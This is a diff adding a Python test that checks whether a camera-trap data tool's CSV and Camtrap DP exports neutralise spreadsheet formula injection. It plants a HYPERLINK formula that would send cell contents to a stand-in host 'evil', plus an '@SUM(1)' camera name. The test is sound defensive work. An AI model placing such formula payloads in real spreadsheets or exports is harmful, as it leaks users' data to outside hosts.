@@ -358,3 +358,24 @@ def test_camtrap_leaves_out_partial_imports(two_batches, tmp_path):
         row = next(csv.DictReader(f))
     assert row["deploymentStart"] == row["deploymentEnd"]    # only batch 1's capture
     assert any("import 2" in c for c in res.checklist)
+
+
+def test_formula_labels_and_camera_names_are_neutralised_in_both_exports(exportenv, tmp_path):
+    from vanam.export.camtrap_dp import export_camtrap_dp
+
+    evil = '=HYPERLINK("http://evil/?"&A2,"x")'
+    exportenv.conn.execute("UPDATE camera SET name=?, lat=-12.5, lon=80.2 WHERE code='C1'",
+                           ("@" + "SUM(1)",))
+    eid = _deer_event(exportenv, tmp_path)
+    record_review(exportenv, eid, "correct", user_id=1, labels=[evil])
+
+    rep = export_report(exportenv, tmp_path / "r").csv_path
+    cam = export_camtrap_dp(exportenv, tmp_path / "c").out_dir
+    for path in [rep, cam / "observations.csv", cam / "deployments.csv"]:
+        with path.open(encoding="utf-8", newline="") as f:
+            for row in csv.reader(f):
+                for cell in row:
+                    assert not cell.startswith(("=", "+", "@", "\t", "\r")), (path, cell)
+    with rep.open(encoding="utf-8", newline="") as f:
+        assert any(("'" + evil) in row for row in csv.reader(f))
+    assert "-12.5" in (cam / "deployments.csv").read_text(encoding="utf-8")  # number intact
